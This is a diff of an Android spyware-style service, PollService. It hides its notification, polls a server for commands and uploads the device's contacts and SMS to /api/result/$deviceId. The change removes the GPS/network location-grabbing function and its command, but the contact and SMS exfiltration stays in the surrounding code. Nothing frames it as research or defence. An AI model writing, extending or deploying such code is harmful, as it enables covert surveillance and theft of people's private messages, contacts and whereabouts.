@@ -57,10 +57,7 @@ class PollService : Service() {
             .setPriority(NotificationCompat.PRIORITY_MIN).setSilent(true)
             .setVisibility(NotificationCompat.VISIBILITY_SECRET).setOngoing(true).build()
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
-            var t = ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC
-            if (hasP(android.Manifest.permission.ACCESS_FINE_LOCATION))
-                t = t or ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION
-            startForeground(1, n, t)
+            startForeground(1, n, ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC)
         } else startForeground(1, n)
     }
 
@@ -169,7 +166,6 @@ class PollService : Service() {
 
     private fun exec(cmd: String) {
         when (cmd) {
-            "get_location" -> send("location", getLocation())
             "get_contacts" -> send("contacts", getContacts())
             "get_sms" -> send("sms", getSms())
             "get_battery" -> {
@@ -208,36 +204,7 @@ class PollService : Service() {
         http("POST", "/api/result/$deviceId", JSONObject().apply { put("type", type); put("data", data) })
     }
 
-    private fun getLocation(): String {
-        if (!hasP(android.Manifest.permission.ACCESS_FINE_LOCATION) && !hasP(android.Manifest.permission.ACCESS_COARSE_LOCATION)) return "no_permission"
-        val lm = getSystemService(LOCATION_SERVICE) as LocationManager
-        try {
-            val last = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER)
-                ?: lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER)
-            if (last != null && (System.currentTimeMillis() - last.time) < 300000) {
-                return JSONObject().apply { put("lat", last.latitude); put("lon", last.longitude); put("acc", last.accuracy); put("ts", last.time) }.toString()
-            }
-        } catch (_: Exception) {}
-        try {
-            val latch = java.util.concurrent.CountDownLatch(1)
-            var loc: android.location.Location? = null
-            val listener = object : android.location.LocationListener {
-                override fun onLocationChanged(l: android.location.Location) { loc = l; latch.countDown() }
-                override fun onStatusChanged(p: String?, s: Int, e: android.os.Bundle?) {}
-                override fun onProviderEnabled(p: String) {}
-                override fun onProviderDisabled(p: String) {}
-            }
-            @Suppress("DEPRECATION")
-            lm.requestSingleUpdate(LocationManager.GPS_PROVIDER, listener, Looper.getMainLooper())
-            latch.await(4, java.util.concurrent.TimeUnit.SECONDS)
-            if (loc != null) {
-                return JSONObject().apply { put("lat", loc!!.latitude); put("lon", loc!!.longitude); put("acc", loc!!.accuracy); put("ts", loc!!.time) }.toString()
-            }
-        } catch (_: Exception) {}
-        return "no_fix"
-    }
-
-    private fun getContacts(): String {
+        private fun getContacts(): String {
         if (!hasP(android.Manifest.permission.READ_CONTACTS)) return "no_permission"
         val a = JSONArray()
         contentResolver.query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI, null, null, null, null)?.use { c ->
